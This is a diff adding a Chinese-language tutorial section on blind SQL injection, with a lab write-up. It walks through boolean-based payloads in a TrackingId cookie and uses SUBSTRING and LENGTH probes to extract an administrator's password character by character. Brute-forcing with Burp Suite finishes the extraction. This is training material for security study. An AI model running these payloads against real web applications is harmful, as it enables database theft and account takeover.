@@ -345,3 +345,103 @@ SELECT * FROM all_tab_columns WHERE table_name = 'USERS'
 ![2026_11_29_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_20_8.png)
 
 
+## 什么是盲 SQL 注入？
+
+当应用程序受到 SQL 注入攻击时，但响应不包含 SQL 查询的结果或任何数据库错误的信息，这时候 union 注入攻击就没有用了，这时候就要用到 sql 盲注。
+
+### 通过触发条件响应来利用盲 SQL 注入
+
+考虑一个使用跟踪 Cookie 收集使用数据分析的应用程序。对应用程序的请求包含如下 cookie 头：
+
+```
+Cookie: TrackingId=u5YD3PapBcR4lN3e7Tj4
+```
+
+当处理包含 cookie 的请求时，应用程序会使用 SQL 查询 TrackingId 来确定该用户是否为已知用户：
+
+```sql
+SELECT TrackingId FROM TrackedUsers WHERE TrackingId = 'u5YD3PapBcR4lN3e7Tj4'
+```
+
+此查询存在 SQL 注入的漏洞，但查询结果不会返回给用户。然而，应用程序的行为会根据查询是否返回任何数据而有所不同。如果你提交已识别的查询，查询会返回数据，并在回复中显示“欢迎回来”的信息。
+
+这种行为足以利用盲 SQL 注入漏洞。您可以通过根据注入的条件触发不同响应来获取信息。
+
+为了理解该漏洞如何工作，假设发送了两个请求，依次包含以下 cookie 值：
+
+```
+…xyz' AND '1'='1
+…xyz' AND '1'='2
+```
+
+这些值中的第一个值会导致查询返回结果，因为注入的条件为真。因此 `AND '1'='1`，会显示“欢迎回来”消息。
+第二个值会导致查询不返回任何结果，因为注入的条件为假。“欢迎回来”的信息并不是显示。
+这使我们能够确定任何单一注入条件的答案，并逐块提取数据。
+
+例如，假设有一个名为 Users 的表，列为 Username 和 Password，以及一个名为 Administrator 的用户。您可以通过发送一系列输入，逐个字符测试密码来确定该用户的密码。
+
+为此，请从以下输入开始：
+
+```
+xyz' AND SUBSTRING((SELECT Password FROM Users WHERE Username = 'Administrator'), 1, 1) > 'm
+```
+
+这返回“欢迎回来”消息，表示注入的条件为真，因为密码的第一个字符大于 m。
+
+接下来，我们发送以下输入：
+
+```
+xyz' AND SUBSTRING((SELECT Password FROM Users WHERE Username = 'Administrator'), 1, 1) > 't
+```
+
+这不会返回“欢迎回来”消息，表示注入的条件为假，因为密码的第一个字符不大于 t。
+
+最终，我们发送以下输入，返回“欢迎回来”消息，从而确认密码的第一个字符是 s：
+
+```
+xyz' AND SUBSTRING((SELECT Password FROM Users WHERE Username = 'Administrator'), 1, 1) = 's
+```
+
+我们可以继续这个过程，直到获取用户 Administrator 的完整密码。
+
+### 例题9：带条件响应的盲 SQL 注入
+
+该题给我们提供了数据库名，表名，列名，让我们查 Administrator 的密码。
+
+测试发现的确存在布尔盲注，`***'AND 1=1 -- 返回welcome`，`***'AND 1=2 -- 则没有`。
+
+然后我们验证一下，
+
+```
+' AND (SELECT 'a' FROM users LIMIT 1)=a --  
+```
+
+结果为真，确认存在名为 users 的表。
+
+```
+' AND (SELECT 'a' FROM users WHERE username='administrator')=a -- 
+```
+
+结果为真，确认存在名为 administrator 的用户。
+
+下一步是确定用户密码中有多少字符。
+
+```
+AND (SELECT 'a' FROM users WHERE username='administrator' AND LENGTH(password)>1)=a -- 
+```
+
+为真，确认密码长度大于 1 个字符。经过后面的测试得出密码长度为 20。
+
+然后用
+
+```
+' AND (SELECT SUBSTRING(password,1,1) FROM users WHERE username='administrator')=a -- 
+```
+
+获取密码，这边用 bp 的爆破去获取密码，懒得写脚本。
+
+![2026_11_29_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_21_1.png)
+
+![2026_11_29_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_21_2.png)
+
+然后按照顺序拼出密码就好了。
